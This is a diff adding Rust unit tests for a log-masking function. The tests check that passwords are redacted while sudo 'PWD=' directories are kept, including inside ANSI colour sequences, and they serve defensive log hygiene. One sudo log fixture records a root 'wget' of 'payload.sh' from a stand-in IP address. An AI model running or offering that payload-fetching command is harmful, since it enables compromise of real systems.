@@ -1389,6 +1389,12 @@ fn pwd_is_a_directory_in_a_sudo_entry_and_a_password_elsewhere() {
         "Mar 15 02:15:07 web-01 sudo[4011]: backup : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/wget http://198.51.100.12/payload.sh",
         "alice : TTY=pts/0 ; CHROOT=/srv/jail ; PWD=/home/alice ; USER=root ; COMMAND=/bin/ls",
         "alice : 3 incorrect password attempts ; TTY=pts/0 ; PWD=/tmp/my dir ; USER=root ; COMMAND=/bin/ls",
+        // With no TTY sudo leaves the field out, so PWD opens the entry or follows the reason or HOST.
+        "<85>Dec  2 02:37:40 mail.example.com sudo:    alice : PWD=/ ; USER=root ; COMMAND=/usr/bin/true",
+        "<85>1 2026-12-02T02:37:40.174594+00:00 mail.example.com sudo - - -     alice : PWD=/ ; USER=root ; COMMAND=/usr/bin/true",
+        "jenkins : a password is required ; PWD=/var/lib/jenkins ; USER=root ; COMMAND=/bin/ls",
+        "alice : HOST=web-01 ; PWD=/srv ; USER=root ; COMMAND=/bin/ls",
+        "first\nalice : PWD=/ ; USER=root ; COMMAND=/bin/ls",
     ];
     for line in sudo {
         assert_eq!(masked(line), line);
@@ -1417,6 +1423,30 @@ fn pwd_is_a_directory_in_a_sudo_entry_and_a_password_elsewhere() {
         (
             "Uid=sa ; PWD=hunter2 ; USER=root",
             "Uid=sa ; PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            " : PWD=hunter2 ; USER=root",
+            " : PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "alice : PWD=hunter2 ; COMMAND=/bin/ls",
+            "alice : PWD=[REDACTED] ; COMMAND=/bin/ls",
+        ),
+        (
+            "alice : pwd=hunter2 ; USER=root",
+            "alice : pwd=[REDACTED] ; USER=root",
+        ),
+        (
+            "alice :\nUid=sa ; PWD=hunter2 ; USER=root",
+            "alice :\nUid=sa ; PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "Server=db;Uid=sa : x;PWD=hunter2 ; USER=root",
+            "Server=db;Uid=sa : x;PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "conn : Server=db ; PWD=hunter2 ; USER=sa",
+            "conn : Server=db ; PWD=[REDACTED] ; USER=sa",
         ),
     ] {
         assert_eq!(masked(line), want, "{line}");
@@ -2751,6 +2781,7 @@ fn long_lines(k: usize) -> Vec<String> {
         "password=\u{201c}a ".repeat(15_000 * k),
         "password: \u{201e}a ".repeat(15_000 * k),
         "TTY=x ; PWD=a ".repeat(15_000 * k),
+        "u : x:y ; PWD=a ".repeat(10_000 * k),
     ]
 }
 
@@ -3308,14 +3339,47 @@ fn zero_width_and_bidi_characters_inside_a_key_or_a_value_do_not_split_it() {
     }
 }
 
-/// An ANSI colour sequence between a key and its value or inside the key
-/// leaves the value masked, and the sequence stays in the text.
+/// An ANSI colour sequence between a key and its value, inside the key or
+/// closing the value leaves the value masked, and the sequence stays in the
+/// text. The first two rows are the pairs structlog's `ConsoleRenderer` and
+/// tracing-subscriber's default format write with colour on: structlog's
+/// `KeyValueColumnFormatter` in
+/// <https://github.com/hynek/structlog/blob/main/src/structlog/dev.py> and
+/// `DefaultVisitor::record_debug` in
+/// <https://github.com/tokio-rs/tracing/blob/master/tracing-subscriber/src/fmt/format/mod.rs>.
 #[test]
 fn ansi_colour_sequences_around_a_key_and_value_do_not_hide_the_value() {
     for (text, want) in [
         (
+            "\x1b[36mpassword\x1b[0m=\x1b[35mhunter2\x1b[0m \x1b[36muser\x1b[0m=\x1b[35malice\x1b[0m"
+                .to_owned(),
+            format!(
+                "\x1b[36mpassword\x1b[0m=\x1b[35m{MASK}\x1b[0m \x1b[36muser\x1b[0m=\x1b[35malice\x1b[0m"
+            ),
+        ),
+        (
+            "\x1b[3mpassword\x1b[0m\x1b[2m=\x1b[0m\"hunter2\" \x1b[3muser\x1b[0m\x1b[2m=\x1b[0m\"alice\""
+                .to_owned(),
+            format!(
+                "\x1b[3mpassword\x1b[0m\x1b[2m=\x1b[0m\"{MASK}\" \x1b[3muser\x1b[0m\x1b[2m=\x1b[0m\"alice\""
+            ),
+        ),
+        (
+            "password=\x1b[31mhunter2\x1b[0m".to_owned(),
+            format!("password=\x1b[31m{MASK}\x1b[0m"),
+        ),
+        (
+            "password: \x1b[31mhunter2\x1b[0m\x1b[1m, user: bob".to_owned(),
+            format!("password: \x1b[31m{MASK}\x1b[0m\x1b[1m, user: bob"),
+        ),
+        // A colour sequence inside the value is part of it.
+        (
+            "password=hun\x1b[1mter2\x1b[0m next".to_owned(),
+            format!("password={MASK}\x1b[0m next"),
+        ),
+        (
             "password\x1b[0m=\x1b[31mhunter2\x1b[0m next".to_owned(),
-            format!("password\x1b[0m=\x1b[31m{MASK} next"),
+            format!("password\x1b[0m=\x1b[31m{MASK}\x1b[0m next"),
         ),
         (
             "pass\x1b[1mword=hunter2 next".to_owned(),
@@ -3323,7 +3387,7 @@ fn ansi_colour_sequences_around_a_key_and_value_do_not_hide_the_value() {
         ),
         (
             "\x1b[1;31mpassword\x1b[0m: \x1b[33mhunter2\x1b[0m".to_owned(),
-            format!("\x1b[1;31mpassword\x1b[0m: \x1b[33m{MASK}"),
+            format!("\x1b[1;31mpassword\x1b[0m: \x1b[33m{MASK}\x1b[0m"),
         ),
         (
             "password\x1b[0m\x1b[1m = \x1b[0m\x1b[32mhunter2 next".to_owned(),
